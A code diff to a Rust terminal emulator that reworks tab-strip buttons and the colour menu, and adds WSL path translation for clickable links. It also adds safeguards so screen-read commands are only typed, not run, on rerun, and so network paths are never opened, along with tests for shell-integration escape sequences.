+                        // and a little past it, where the pane (drawn next) covers its lower edge.
+                        let alike = tp.dark == p.dark;
+                        let bottom = rect.bottom() + STRIP_BOTTOM as f32;
+                        if alike {
+                            // Terminal and app look alike: a hairline under the strip, open under this tab.
+                            let bar = ui.max_rect();
+                            ui.painter().hline(bar.left() - 8.0..=bar.right() + 10.0, bottom - 0.5, egui::Stroke::new(1.0, p.border));
+                        }
+                        let tab = egui::Rect::from_min_max(rect.min, egui::pos2(rect.right(), bottom + 2.0));
+                        ui.painter().rect(tab, egui::CornerRadius { nw: 7, ne: 7, sw: 0, se: 0 }, tp.bg, egui::Stroke::new(1.0, if alike { p.border } else { tp.bg }), egui::StrokeKind::Inside);
                     } else if h > 0.0 {
                         ui.painter().rect_filled(rect, 7.0, p.bg3.gamma_multiply(h));
                     }
@@ -1207,7 +1441,10 @@ impl Terminal {
                         ui.painter().circle_filled(c, 3.2, if ok { OK_GREEN } else { FAIL_RED });
                     }
                     ui.painter().galley(egui::pos2(rect.left() + 31.0, rect.center().y - galley.size().y / 2.0), galley, tcol);
-                    let b = b.on_hover_text(format!("{} — {}", t.profile.name, t.cur_dir().display()));
+                    // Built only when the tooltip shows.
+                    let b = b.on_hover_ui(|ui| {
+                        ui.label(format!("{} — {}", t.profile.name, t.cur_dir().display()));
+                    });
                     if b.clicked() {
                         self.active = i;
                         self.want_focus = true;
@@ -1243,7 +1480,8 @@ impl Terminal {
                     }
                     ui.separator();
                     ui.label(RichText::new("SSH").size(11.5).color(p.fg3));
-                    for (i, h) in self.ssh.iter().enumerate() {
+                    let hosts = ssh_cell().lock().unwrap().clone();
+                    for (i, h) in hosts.iter().enumerate() {
                         let b = ui.button(format!("{}  ·  {}", h.name, h.target));
                         if b.clicked() {
                             ssh_open = Some((h.name.clone(), h.args()));
@@ -1275,20 +1513,21 @@ impl Terminal {
                     for pr in &self.profiles {
                         if ui.radio(pr.id == self.default_profile, pr.name.as_str()).clicked() {
                             self.default_profile = pr.id.to_string();
-                            self.persist();
+                            self.persist(Changed::Profile);
                         }
                     }
                 });
                 ui.with_layout(egui::Layout::right_to_left(egui::Align::Center), |ui| {
                     if self.embedded.is_none() {
-                        crate::kit::icon_btn(ui, p, "info", "").on_hover_text(crate::i18n::t("Ctrl+Shift+T tab mới · Ctrl+Shift+W đóng · Ctrl+= / Ctrl+- cỡ chữ · chuột phải: copy/dán"));
+                        chip_btn(ui, p, "info", "").on_hover_text(crate::i18n::t("Ctrl+Shift+T tab mới · Ctrl+Shift+W đóng · Ctrl+= / Ctrl+- cỡ chữ · chuột phải: copy/dán"));
                     }
-                    let cb = crate::kit::icon_btn(ui, p, "palette", crate::i18n::t("Màu Terminal"));
+                    let cb = chip_btn_on(ui, p, "palette", crate::i18n::t("Màu Terminal"), self.colors_open);
                     let mut picked: Option<Colors> = None;
-                    if std::mem::take(&mut self.demo_colors) {
-                        egui::Popup::open_id(ui.ctx(), egui::Popup::default_response_id(&cb));
+                    if std::mem::take(&mut self.demo_colors) || cb.clicked() {
+                        self.colors_open = !self.colors_open;
                     }
-                    egui::Popup::menu(&cb).close_behavior(egui::PopupCloseBehavior::CloseOnClickOutside).show(|ui| {
+                    let mut open = self.colors_open;
+                    let menu = egui::Popup::menu(&cb).open_bool(&mut open).close_behavior(egui::PopupCloseBehavior::IgnoreClicks).show(|ui| {
                         ui.set_width(236.0);
                         let cur = colors();
                         let h = |v: u32| Color32::from_rgb((v >> 16) as u8, (v >> 8) as u8, v as u8);
@@ -1301,9 +1540,12 @@ impl Terminal {
                                 ui.painter().rect_filled(r, 6.0, p.bg3);
                             }
                             let sw = egui::Rect::from_min_size(egui::pos2(r.left() + 8.0, r.center().y - 9.0), egui::vec2(34.0, 18.0));
-                            ui.painter().rect(sw, 4.0, bg, egui::Stroke::new(1.0, p.border), egui::StrokeKind::Inside);
+                            // A border that shows a dark swatch on a dark menu.
+                            ui.painter().rect(sw, 4.0, bg, egui::Stroke::new(1.0, crate::kit::mix(p.border, p.fg, 0.35)), egui::StrokeKind::Inside);
                             ui.painter().text(sw.center(), egui::Align2::CENTER_CENTER, ">_", egui::FontId::monospace(10.5), fg);
-                            ui.painter().text(egui::pos2(sw.right() + 10.0, r.center().y), egui::Align2::LEFT_CENTER, name, egui::FontId::proportional(13.0), if on { p.accent } else { p.fg });
+                            // The selected row: the fill marks it, the text stays readable on it.
+                            let font = if on { egui::FontId::new(13.0, crate::theme::semibold()) } else { egui::FontId::proportional(13.0) };
+                            ui.painter().text(egui::pos2(sw.right() + 10.0, r.center().y), egui::Align2::LEFT_CENTER, name, font, p.fg);
                             resp.on_hover_cursor(egui::CursorIcon::PointingHand).clicked()
                         };
                         for (id, name, bg, fg) in COLOR_PRESETS {
@@ -1336,12 +1578,27 @@ impl Terminal {
                             }
                         }
                     });
+                    if let Some(menu) = menu {
+                        // Closed by Esc or a press outside it, unless that press is in a color
+                        // picker (the one popup egui tracks while this menu is open).
+                        let picker = egui::Popup::is_any_open(ui.ctx());
+                        let (esc, out) = ui.input(|i| (i.key_pressed(egui::Key::Escape), i.pointer.any_pressed() && i.pointer.interact_pos().is_some_and(|at| !menu.response.rect.contains(at) && !cb.rect.contains(at))));
+                        if !picker && (esc || out) {
+                            open = false;
+                        }
+                    }
+                    self.colors_open = open;
                     if let Some(c) = picked {
                         *colors_cell().lock().unwrap() = c;
-                        self.persist();
+                        self.colors_dirty = true;
+                    }
+                    // Dragging in a picker changes the color every frame: one write when it ends.
+                    if self.colors_dirty && !ui.input(|i| i.pointer.any_down()) {
+                        self.colors_dirty = false;
+                        self.persist(Changed::Colors);
                     }
                     if !self.tabs.is_empty() {
-                        let sb = crate::kit::icon_btn(ui, p, "split", crate::i18n::t("Chia màn hình (Alt+Shift+D)"));
+                        let sb = chip_btn(ui, p, "split", crate::i18n::t("Chia màn hình (Alt+Shift+D)"));
                         egui::Popup::menu(&sb).show(|ui| {
                             if ui.button(crate::i18n::t("Chia dọc — cạnh nhau")).clicked() {
                                 split = Some(Some(true));
@@ -1358,7 +1615,7 @@ impl Terminal {
                         });
                     }
                     if let Some(t) = self.tabs.get_mut(self.active) {
-                        if crate::kit::icon_btn(ui, p, "trash", crate::i18n::t("Xoá màn hình và lịch sử cuộn")).clicked() {
+                        if chip_btn(ui, p, "trash", crate::i18n::t("Xoá màn hình và lịch sử cuộn")).clicked() {
                             {
                                 let mut g = t.parser.lock().unwrap();
                                 g.screen_mut().clear_scrollback();
@@ -1368,12 +1625,12 @@ impl Terminal {
                             t.send(cmd);
                             self.want_focus = true;
                         }
-                        if crate::kit::icon_btn(ui, p, "search", crate::i18n::t("Tìm trong output (Ctrl+Shift+F)")).clicked() {
+                        if chip_btn(ui, p, "search", crate::i18n::t("Tìm trong output (Ctrl+Shift+F)")).clicked() {
                             self.find.get_or_insert_with(Find::default).focus = true;
                         }
                         // Commands run in this tab (shell integration), newest first.
                         let blocks: Vec<(usize, Block)> = t.parser.lock().unwrap().callbacks().blocks.iter().enumerate().filter(|(_, b)| b.start.is_some()).map(|(i, b)| (i, b.clone())).collect();
-                        let hb = crate::kit::icon_btn(ui, p, "history", crate::i18n::t("Lệnh đã chạy (Ctrl+Shift+↑ / ↓ để nhảy giữa các lệnh)"));
+                        let hb = chip_btn(ui, p, "history", crate::i18n::t("Lệnh đã chạy (Ctrl+Shift+↑ / ↓ để nhảy giữa các lệnh)"));
                         egui::Popup::menu(&hb).show(|ui| {
                             ui.set_min_width(340.0);
                             ui.set_max_width(520.0);
@@ -1393,7 +1650,7 @@ impl Terminal {
                                         }
                                         ui.with_layout(egui::Layout::right_to_left(egui::Align::Center), |ui| {
                                             if b.end.is_some() && ui.small_button("↻").on_hover_text(crate::i18n::t("Chạy lại")).clicked() {
-                                                hist_act = Some(BlockAct::Rerun(b.cmd.clone()));
+                                                hist_act = Some(BlockAct::Rerun(b.cmd.clone(), b.trusted));
                                                 ui.close();
                                             }
                                             if ui.small_button("⧉").on_hover_text(crate::i18n::t("Chép output")).clicked() {
@@ -1420,7 +1677,7 @@ impl Terminal {
                                 launch = Some((cmd, label));
                             }
                         }
-                        ui.label(RichText::new("AI").size(11.0).family(crate::theme::semibold()).color(p.fg3));
+                        ui.label(RichText::new("AI").size(11.0).family(crate::theme::semibold()).color(p.fg2));
                     }
                 });
             });
@@ -1434,11 +1691,7 @@ impl Terminal {
                     ctx.copy_text(text);
                     crate::kit::toast(ctx, crate::kit::Kind::Ok, crate::i18n::tf(format!("Đã chép {n} dòng output")));
                 }
-                BlockAct::Rerun(c) => {
-                    scroll_to_bottom(t);
-                    t.paste(&c);
-                    t.send(b"\r");
-                }
+                BlockAct::Rerun(c, trusted) => rerun(ctx, t, &c, trusted),
                 BlockAct::CopyCmd(c) => ctx.copy_text(c),
             }
             self.want_focus = true;
@@ -1457,7 +1710,7 @@ impl Terminal {
         }
         if zoom_in || zoom_out {
             self.font = (self.font + if zoom_in { 1.0 } else { -1.0 }).clamp(9.0, 28.0);
-            self.persist();
+            self.persist(Changed::Font);
         }
         if let Some(i) = close {
             self.tabs.remove(i);
@@ -1485,10 +1738,13 @@ impl Terminal {
             self.open_ssh(ctx, title, args);
         }
         if let Some(i) = ssh_del {
-            if i < self.ssh.len() {
-                self.ssh.remove(i);
-                self.persist();
+            {
+                let mut ssh = ssh_cell().lock().unwrap();
+                if i < ssh.len() {
+                    ssh.remove(i);
+                }
             }
+            self.persist(Changed::Ssh);
         }
         if ssh_edit.is_some() {
             self.ssh_form = ssh_edit;
@@ -1555,11 +1811,14 @@ impl Terminal {
         if h.name.trim().is_empty() {
             h.name = h.target.trim().to_string();
         }
-        match idx {
-            Some(i) if i < self.ssh.len() => self.ssh[i] = h.clone(),
-            _ => self.ssh.push(h.clone()),
+        {
+            let mut ssh = ssh_cell().lock().unwrap();
+            match idx {
+                Some(i) if i < ssh.len() => ssh[i] = h.clone(),
+                _ => ssh.push(h.clone()),
+            }
         }
-        self.persist();
+        self.persist(Changed::Ssh);
         if act == 2 {
             self.open_ssh(ctx, h.name.clone(), h.args());
         }
@@ -1574,8 +1833,38 @@ impl Terminal {
     }
 }
 
+/// A brand colour lifted to a readable brightness for the dark theme (Codex's green and
+/// Copilot's purple are dim on a dark panel); bright ones are left alone.
+fn on_dark(c: Color32) -> Color32 {
+    let lum = (0.299 * c.r() as f32 + 0.587 * c.g() as f32 + 0.114 * c.b() as f32) / 255.0;
+    crate::kit::mix(c, Color32::WHITE, ((0.62 - lum) / (1.0 - lum)).clamp(0.0, 1.0))
+}
+
+/// An icon-only chip for the right of the tab strip: the outline and height of the agent chips.
+/// It looks pressed while its own menu is open.
+fn chip_btn(ui: &mut egui::Ui, p: &Palette, icon: &str, tip: &str) -> egui::Response {
+    chip_btn_on(ui, p, icon, tip, false)
+}
+
+/// `on`: pressed, for a menu whose open state is not egui's.
+fn chip_btn_on(ui: &mut egui::Ui, p: &Palette, icon: &str, tip: &str, on: bool) -> egui::Response {
+    let (rect, resp) = ui.allocate_exact_size(egui::vec2(26.0, 26.0), egui::Sense::click());
+    let (h, d) = crate::kit::anim(ui, &resp);
+    let open = on || egui::Popup::is_id_open(ui.ctx(), egui::Popup::default_response_id(&resp));
+    let r = rect.shrink2(egui::vec2(1.0, 1.0)).translate(egui::vec2(0.0, d));
+    let (fill, stroke, fg) = if open {
+        (crate::kit::mix(p.panel, p.accent, 0.2), crate::kit::mix(p.border, p.accent, 0.7), p.fg)
+    } else {
+        (crate::kit::mix(p.panel, p.accent, 0.10 * h + 0.04 * d), crate::kit::mix(p.border, p.accent, 0.55 * h), crate::kit::mix(p.fg2, p.fg, h))
+    };
+    ui.painter().rect(r, 7.0, fill, egui::Stroke::new(1.0, stroke), egui::StrokeKind::Inside);
+    crate::icons::paint(ui, egui::Rect::from_center_size(r.center(), egui::vec2(15.0, 15.0)), icon, 15.0, fg);
+    if tip.is_empty() { resp } else { resp.on_hover_text(tip) }
+}
+
 /// A small pill button with a coloured dot, for the agent quick-launch row.
 fn agent_btn(ui: &mut egui::Ui, p: &Palette, label: &str, dot: Color32) -> egui::Response {
+    let dot = if p.dark { on_dark(dot) } else { dot };
     let font = egui::FontId::new(12.0, crate::theme::semibold());
     let tw = ui.fonts_mut(|f| f.layout_no_wrap(label.to_string(), font.clone(), p.fg).size().x);
     let (rect, resp) = ui.allocate_exact_size(egui::vec2(tw + 34.0, 26.0), egui::Sense::click());
@@ -1708,8 +1997,9 @@ enum Link {
 }
 
 /// The link under column `col` of `line`: (first column, end column, link). Paths are
-/// resolved against `cwd` and must exist.
-fn link_at(line: &str, col: usize, cwd: &Path) -> Option<(usize, usize, Link)> {
+/// resolved against `cwd` and must exist. In a WSL session (`wsl` is the distro) an absolute
+/// path is a Linux one.
+fn link_at(line: &str, col: usize, cwd: &Path, wsl: Option<&str>) -> Option<(usize, usize, Link)> {
     let chars: Vec<char> = line.chars().collect();
     if col >= chars.len() || chars[col].is_whitespace() {
         return None;
@@ -1747,18 +2037,85 @@ fn link_at(line: &str, col: usize, cwd: &Path) -> Option<(usize, usize, Link)> {
         return None;
     }
     let raw = PathBuf::from(path_text.replace('/', std::path::MAIN_SEPARATOR_STR));
-    let full = if raw.is_absolute() { raw } else { cwd.join(raw) };
+    let linux = wsl.filter(|_| path_text.starts_with('/')).and_then(|distro| wsl_to_win(distro, &path_text));
+    let full = match linux {
+        Some(p) => p,
+        None if raw.is_absolute() => raw,
+        None => cwd.join(raw),
+    };
+    if is_remote(&full.to_string_lossy()) {
+        return None;
+    }
     if !full.is_file() {
         return None;
     }
     Some((a, b, Link::File(full, nums.first().copied().unwrap_or(0), nums.get(1).copied().unwrap_or(0))))
 }
 
+/// "Run again": types the command and presses Enter, but only for text the shell's hook sent.
+/// Text read off the screen is typed in one line and left for the user to check and run.
+fn rerun(ctx: &egui::Context, t: &mut Session, cmd: &str, trusted: bool) {
+    scroll_to_bottom(t);
+    if trusted {
+        t.paste(cmd);
+        t.send(b"\r");
+    } else {
+        t.paste(&cmd.replace(['\r', '\n'], " "));
+        crate::kit::toast(ctx, crate::kit::Kind::Ok, crate::i18n::t("Đã gõ lại lệnh — nhấn Enter để chạy"));
+    }
+}
+
+/// A network path (\\host\… or //host/…) that is not a WSL distro's. Program output can name
+/// one (as the folder, or as a link): looking at it waits on the network and sends the user's
+/// Windows credentials to that host, so it is never touched.
+fn is_remote(path: &str) -> bool {
+    let p = path.replace('/', "\\").to_ascii_lowercase();
+    p.starts_with("\\\\") && !p.starts_with("\\\\wsl.localhost\\") && !p.starts_with("\\\\wsl$\\")
+}
+
+/// Visible row `r` as text with the cell column of each char and, last, the column after the
+/// row: a wide glyph (emoji, CJK) takes two cells and a cell can hold several chars.
+fn row_cells(s: &vt100::Screen, r: u16) -> (String, Vec<u16>) {
+    let cols = s.size().1.get();
+    let (mut text, mut at) = (String::new(), vec![]);
+    for c in 0..cols {
+        let Some(cell) = s.cell(r, c) else { break };
+        if cell.is_wide_continuation() {
+            continue;
+        }
+        let t = cell.contents();
+        if t.is_empty() {
+            text.push(' ');
+            at.push(c);
+        }
+        for ch in t.chars() {
+            text.push(ch);
+            at.push(c);
+        }
+    }
+    at.push(cols);
+    (text, at)
+}
+
+/// The link under cell (`r`, `c`) of the visible screen: (first column, end column, link), in
+/// cells.
+fn link_at_cell(s: &vt100::Screen, r: u16, c: u16, cwd: &Path, wsl: Option<&str>) -> Option<(u16, u16, Link)> {
+    let (text, at) = row_cells(s, r);
+    let i = match at[..at.len() - 1].binary_search(&c) {
+        Ok(i) => i,
+        // The second half of a wide glyph.
+        Err(i) => i.checked_sub(1)?,
+    };
+    let (a, b, link) = link_at(&text, i, cwd, wsl)?;
+    Some((at[a], at[b], link))
+}
+
 /// What a click on a command block asks for.
 enum BlockAct {
     CopyCmd(String),
     CopyOut(usize),
-    Rerun(String),
+    /// The command and whether its text came in a mark (else it is only typed in, not run).
+    Rerun(String, bool),
     Show(usize),
 }
 
@@ -1843,6 +2200,11 @@ fn blocks_overlay(ui: &egui::Ui, p: &Palette, s: &vt100::Screen, cb: &Cb, area: 
             (Some(_), None) => b.took.map(fmt_took).unwrap_or_default(),
         };
         let galley = painter.layout_no_wrap(status, egui::FontId::proportional(11.5), col);
+        // On hover the command itself, so what "copy" and "run again" will use is in view.
+        let shown: String = if hovered { b.cmd.replace('\n', " ") } else { String::new() };
+        let shown: String = if shown.chars().count() > 48 { shown.chars().take(47).chain(['…']).collect() } else { shown };
+        let cmd_galley = painter.layout_no_wrap(shown, egui::FontId::monospace(11.5), p.fg2);
+        let cmd_w = if hovered { cmd_galley.size().x + 10.0 } else { 0.0 };
         let btns: &[(&str, &str)] = if hovered && b.end.is_some() {
             &[("copy", "Chép lệnh"), ("file", "Chép output"), ("refresh", "Chạy lại")]
         } else if hovered {
@@ -1851,17 +2213,20 @@ fn blocks_overlay(ui: &egui::Ui, p: &Palette, s: &vt100::Screen, cb: &Cb, area: 
             &[]
         };
         let bw = 22.0;
-        let w = galley.size().x + 16.0 + btns.len() as f32 * bw + if btns.is_empty() { 0.0 } else { 6.0 };
+        let w = cmd_w + galley.size().x + 16.0 + btns.len() as f32 * bw + if btns.is_empty() { 0.0 } else { 6.0 };
         let h = (rh - 1.0).max(16.0);
         let ytop = if r0 >= 0 { y0 + 0.5 } else { area.top() + 0.5 };
         let pill = egui::Rect::from_min_size(egui::pos2(outer.right() - 10.0 - w, ytop), egui::vec2(w, h));
         painter.rect(pill, 6.0, p.bg2, egui::Stroke::new(1.0, p.border), egui::StrokeKind::Inside);
-        painter.galley(egui::pos2(pill.left() + 8.0, pill.center().y - galley.size().y / 2.0), galley, col);
+        painter.galley(egui::pos2(pill.left() + 8.0, pill.center().y - cmd_galley.size().y / 2.0), cmd_galley, p.fg2);
+        painter.galley(egui::pos2(pill.left() + 8.0 + cmd_w, pill.center().y - galley.size().y / 2.0), galley, col);
         let mut x = pill.right() - 3.0 - btns.len() as f32 * bw;
         for (k, (icon, tip)) in btns.iter().enumerate() {
             let r = egui::Rect::from_min_size(egui::pos2(x, pill.top() + 1.0), egui::vec2(bw - 2.0, h - 2.0));
             x += bw;
-            let resp = ui.interact(r, egui::Id::NULL.with(("term-block", id, i, k)), egui::Sense::click()).on_hover_text(crate::i18n::t(tip));
+            let resp = ui.interact(r, egui::Id::NULL.with(("term-block", id, i, k)), egui::Sense::click());
+            // "Run again" says exactly what it will run.
+            let resp = if k == 2 { resp.on_hover_text(format!("{}\n{}", crate::i18n::t(tip), b.cmd)) } else { resp.on_hover_text(crate::i18n::t(tip)) };
             if resp.hovered() {
                 painter.rect_filled(r, 4.0, crate::theme::bg4(p));
             }
@@ -1870,7 +2235,7 @@ fn blocks_overlay(ui: &egui::Ui, p: &Palette, s: &vt100::Screen, cb: &Cb, area: 
                 act = Some(match k {
                     0 => BlockAct::CopyCmd(b.cmd.clone()),
                     1 => BlockAct::CopyOut(i),
-                    _ => BlockAct::Rerun(b.cmd.clone()),
+                    _ => BlockAct::Rerun(b.cmd.clone(), b.trusted),
                 });
             }
         }
@@ -1944,16 +2309,9 @@ fn enter_mark(t: &Session) {
         return;
     }
     let cb = p.callbacks();
-    let Some((bl, bc)) = cb.blocks.last().filter(|b| b.start.is_none() && b.end.is_none()).and_then(|b| b.input) else { return };
-    let top = cb.top(s);
-    let (cr, cc) = s.cursor_position();
-    if bl < top {
-        return;
-    }
-    let br = (bl - top) as u16;
-    let text = s.contents_between(br, bc, cr, cc);
+    let Some(text) = cb.typed(s) else { return };
     let line = cb.abs_cursor(s) + 1;
-    p.callbacks_mut().started(line, text.replace('\n', " "));
+    p.callbacks_mut().started(line, text, false);
 }
 
 fn scroll_to_bottom(t: &Session) {
@@ -2140,7 +2498,7 @@ mod tests {
     use super::*;
 
     fn parser() -> vt100::Parser<Cb> {
-        vt100::Parser::new_with_callbacks(nz(10), nz(60), 100, Cb::default())
+        vt100::Parser::new_with_callbacks(nz(10), nz(60), 100, Cb { nonce: "k".into(), ..Default::default() })
     }
 
     #[test]
@@ -2150,16 +2508,155 @@ mod tests {
         std::fs::write(dir.join("src").join("main.rs"), "x").unwrap();
         let line = "error at src/main.rs:12:5, see https://example.com/a.";
         let at = |s: &str| line.find(s).unwrap() + 1;
-        match link_at(line, at("src/main"), &dir) {
+        match link_at(line, at("src/main"), &dir, None) {
             Some((a, _, Link::File(p, 12, 5))) => {
                 assert_eq!(a, line.find("src").unwrap());
                 assert!(p.ends_with("main.rs"));
             }
             other => panic!("{other:?}"),
         }
-        assert_eq!(link_at(line, at("example"), &dir).map(|l| l.2), Some(Link::Url("https://example.com/a".into())));
-        assert!(link_at(line, at("error"), &dir).is_none());
-        assert!(link_at("nothing/here.txt", 3, &dir).is_none());
+        assert_eq!(link_at(line, at("example"), &dir, None).map(|l| l.2), Some(Link::Url("https://example.com/a".into())));
+        assert!(link_at(line, at("error"), &dir, None).is_none());
+        assert!(link_at("nothing/here.txt", 3, &dir, None).is_none());
+    }
+
+    /// A WSL session before its launcher has named the distro.
+    fn wsl_parser() -> vt100::Parser<Cb> {
+        vt100::Parser::new_with_callbacks(nz(10), nz(60), 100, Cb { wsl: Some(String::new()), nonce: "k".into(), ..Default::default() })
+    }
+
+    #[test]
+    fn wsl_path_translation() {
+        assert_eq!(win_to_wsl(r"C:\Users\me\AppData\Roaming\DevSuite\bash-integration.sh").as_deref(), Some("/mnt/c/Users/me/AppData/Roaming/DevSuite/bash-integration.sh"));
+        assert_eq!(win_to_wsl("D:/a b/c").as_deref(), Some("/mnt/d/a b/c"));
+        assert_eq!(win_to_wsl(r"C:\").as_deref(), Some("/mnt/c/"));
+        // No drive letter: WSL has no mount for it.
+        assert_eq!(win_to_wsl(r"\\server\share\x"), None);
+        assert_eq!(win_to_wsl("relative/x"), None);
+        assert_eq!(win_to_wsl("C:"), None);
+
+        let w = |distro: &str, p: &str| wsl_to_win(distro, p).map(|p| p.to_string_lossy().into_owned());
+        assert_eq!(w("Ubuntu", "/mnt/c/Users/me").as_deref(), Some(r"C:\Users\me"));
+        assert_eq!(w("Ubuntu", "/mnt/d").as_deref(), Some(r"D:\"));
+        assert_eq!(w("Ubuntu", "/home/me/x.rs").as_deref(), Some(r"\\wsl.localhost\Ubuntu\home\me\x.rs"));
+        assert_eq!(w("Ubuntu", "/").as_deref(), Some(r"\\wsl.localhost\Ubuntu\"));
+        // /mnt/wsl is not a drive.
+        assert_eq!(w("Ubuntu", "/mnt/wsl/x").as_deref(), Some(r"\\wsl.localhost\Ubuntu\mnt\wsl\x"));
+        assert_eq!(w("Ubuntu", "relative"), None);
+        // Without the distro's name only the drives can be mapped.
+        assert_eq!(w("", "/home/me"), None);
+        assert_eq!(w("", "/mnt/c/x").as_deref(), Some(r"C:\x"));
+
+        assert_eq!(percent_decode("/a%3Bb%20100%25/Tr%C6%B0%E1%BB%9Dng/%zz%4"), "/a;b 100%/Trường/%zz%4");
+    }
+
+    #[test]
+    fn wsl_launch_line() {
+        let a = wsl_args("C:/Users/me/AppData/Roaming/DevSuite/bash-integration.sh", "n0").unwrap();
+        let a: Vec<&str> = a.iter().map(String::as_str).collect();
+        assert_eq!(a, ["-e", "/bin/sh", "-c", WSL_LAUNCH, "sh", "/mnt/c/Users/me/AppData/Roaming/DevSuite/bash-integration.sh", "n0"]);
+        // A data folder on a network share: plain wsl.exe.
+        assert!(wsl_args("//server/profiles/me/DevSuite/bash-integration.sh", "n0").is_none());
+        // One argument of wsl.exe: one line. Only bash gets the rc file, and only if it can read it.
+        assert!(!WSL_LAUNCH.contains('\n'));
+        assert!(WSL_LAUNCH.contains(r#"*/bash) [ -r "$1" ] && { export DEVSUITE_TERM_NONCE="$2"; exec "$SHELL" --rcfile "$1" -i; };"#));
+        // The rc file is read by bash in WSL: LF only. It reports the folder the WSL way there.
+        let rc = bash_hook_text();
+        assert!(!rc.contains('\r'));
+        assert!(rc.contains("WSL_DISTRO_NAME") && rc.contains("cygpath"));
+    }
+
+    #[test]
+    fn wsl_marks_make_blocks() {
+        let mut p = wsl_parser();
+        let b64 = |s: &str| base64::Engine::encode(&base64::engine::general_purpose::STANDARD, s);
+        // What a session sends (seen in a real one): the launcher names the distro; before each
+        // prompt bash sends D and the folder (OSC 7), A and B go around the prompt, and after
+        // Enter comes C with the command.
+        p.process(b"\x1b]7;file://Ubuntu\x07");
+        assert_eq!(p.callbacks().wsl.as_deref(), Some("Ubuntu"));
+        assert_eq!(p.callbacks().cwd, None);
+        let prompt = |code: i32, dir: &str| format!("\x1b]133;D;k;{code}\x07\x1b]7;file://Ubuntu{dir}\x07\x1b[?2004h\x1b]133;A;k\x07\x1b]0;me@pc: {dir}\x07me@pc:~$ \x1b]133;B;k\x07");
+        let run = |cmd: &str, out: &str| format!("{cmd}\r\n\x1b[?2004l\r\x1b]133;C;k;{}\x07{out}", b64(cmd));
+        p.process(prompt(0, "/mnt/c/Users/me").as_bytes());
+        assert_eq!(p.callbacks().cwd.as_deref(), Some(Path::new(r"C:\Users\me")));
+        let feed = [run("echo hi", "hi\r\n"), prompt(0, "/mnt/c/Users/me"), run("false", ""), prompt(1, "/mnt/c/Users/me"), run("cd /tmp", ""), prompt(0, "/tmp")].concat();
+        p.process(feed.as_bytes());
+        let cb = p.callbacks();
+        let done: Vec<&Block> = cb.blocks.iter().filter(|b| b.start.is_some()).collect();
+        assert_eq!(done.iter().map(|b| b.cmd.as_str()).collect::<Vec<_>>(), ["echo hi", "false", "cd /tmp"]);
+        assert_eq!(done.iter().map(|b| b.exit).collect::<Vec<_>>(), [Some(0), Some(1), Some(0)]);
+        assert!(done.iter().all(|b| b.end.is_some()));
+        assert_eq!((done[0].prompt, done[0].start.unwrap().0, done[0].end.unwrap().0), (0, 1, 2));
+        assert_eq!(cb.cwd.as_deref(), Some(Path::new(r"\\wsl.localhost\Ubuntu\tmp")));
+        assert!(cb.has_c);
+        assert_eq!(cb.unseen, Some(true));
+        // The last prompt is open, waiting for a command.
+        assert!(cb.blocks.last().unwrap().start.is_none());
+    }
+
+    #[test]
+    fn command_kept_out_of_history_is_read_off_the_screen() {
+        // A leading space with HISTCONTROL=ignorespace (Ubuntu's default): bash sends C alone.
+        let mut p = wsl_parser();
+        p.process(b"\x1b]133;D;k;0\x07\x1b]133;A;k\x07me@pc:~$ \x1b]133;B;k\x07 echo spaced\r\n\x1b[?2004l\r\x1b]133;C;k\x07spaced\r\n\x1b]133;D;k;3\x07\x1b]133;A;k\x07me@pc:~$ \x1b]133;B;k\x07");
+        let cb = p.callbacks();
+        assert_eq!(cb.blocks[0].cmd, "echo spaced");
+        assert_eq!(cb.blocks[0].start.unwrap().0, 1);
+        assert_eq!(cb.blocks[0].exit, Some(3));
+        assert_eq!(cb.blocks.len(), 2);
+    }
+
+    #[test]
+    fn wsl_folder_from_the_shell() {
+        let mut p = wsl_parser();
+        // Until the launcher has named the distro only the drives can be mapped.
+        p.process(b"\x1b]7;file://pc/home/me\x07");
+        assert_eq!(p.callbacks().cwd, None);
+        p.process(b"\x1b]7;file://pc/mnt/d/a%3Bb%20100%25\x07");
+        assert_eq!(p.callbacks().cwd.as_deref(), Some(Path::new(r"D:\a;b 100%")));
+        // The host of a URL with a path is not the distro (fish sends the machine's name).
+        assert_eq!(p.callbacks().wsl.as_deref(), Some(""));
+        p.process(b"\x1b]7;file://Ubuntu-24.04\x07\x1b]7;file://pc/home/me/Tr\xc6\xb0\xe1\xbb\x9dng\x07");
+        assert_eq!(p.callbacks().cwd.as_deref(), Some(Path::new(r"\\wsl.localhost\Ubuntu-24.04\home\me\Trường")));
+        // OSC 9;9 with a Linux path, and with a Windows one (wslpath -w in the user's own prompt).
+        p.process(b"\x1b]9;9;/tmp\x07");
+        assert_eq!(p.callbacks().cwd.as_deref(), Some(Path::new(r"\\wsl.localhost\Ubuntu-24.04\tmp")));
+        p.process(b"\x1b]9;9;C:\\Windows\x07");
+        assert_eq!(p.callbacks().cwd.as_deref(), Some(Path::new(r"C:\Windows")));
+        // Not a distro's name: not taken.
+        p.process(b"\x1b]7;file://a b\x07");
+        assert_eq!(p.callbacks().wsl.as_deref(), Some("Ubuntu-24.04"));
+
+        // Outside WSL a Linux path (ssh) is no folder of this machine and nothing names a distro;
+        // a drive path in a URL still is the folder.
+        let mut p = parser();
+        p.process(b"\x1b]7;file://srv/home/me\x07\x1b]7;file://Ubuntu\x07\x1b]9;9;/home/me\x07");
+        assert_eq!(p.callbacks().cwd, None);
+        assert_eq!(p.callbacks().wsl, None);
+        p.process(b"\x1b]7;file://pc/C:/Program%20Files\x07");
+        assert_eq!(p.callbacks().cwd.as_deref(), Some(Path::new("C:/Program Files")));
+    }
+
+    #[test]
+    fn linux_paths_are_links_in_wsl() {
+        let dir = std::env::temp_dir().join("ds-term-wsl-link-test");
+        let file = dir.join("src").join("main.rs");
+        std::fs::create_dir_all(dir.join("src")).unwrap();
+        std::fs::write(&file, "x").unwrap();
+        // Relative paths go through the working folder, as everywhere.
+        assert!(matches!(link_at("src/main.rs:3", 2, &dir, Some("Ubuntu")), Some((0, 13, Link::File(_, 3, 0)))));
+        // The file's Linux path, as a compiler in WSL prints it (a link stops at a space, and
+        // a temp folder without a drive letter has no such path: nothing to check then).
+        let Some(linux) = win_to_wsl(&file.to_string_lossy()).filter(|l| !l.contains(char::is_whitespace)) else { return };
+        let line = format!("error at {linux}:12:5");
+        let col = line.find("/mnt/").unwrap() + 3;
+        match link_at(&line, col, Path::new(r"C:\"), Some("Ubuntu")) {
+            Some((_, _, Link::File(p, 12, 5))) => assert_eq!(p.to_string_lossy().to_lowercase(), file.to_string_lossy().to_lowercase()),
+            other => panic!("{other:?}"),
+        }
+        // Outside WSL the same text is not a path of this machine.
+        assert!(link_at(&line, col, Path::new(r"C:\"), None).is_none());
     }
 
     #[test]
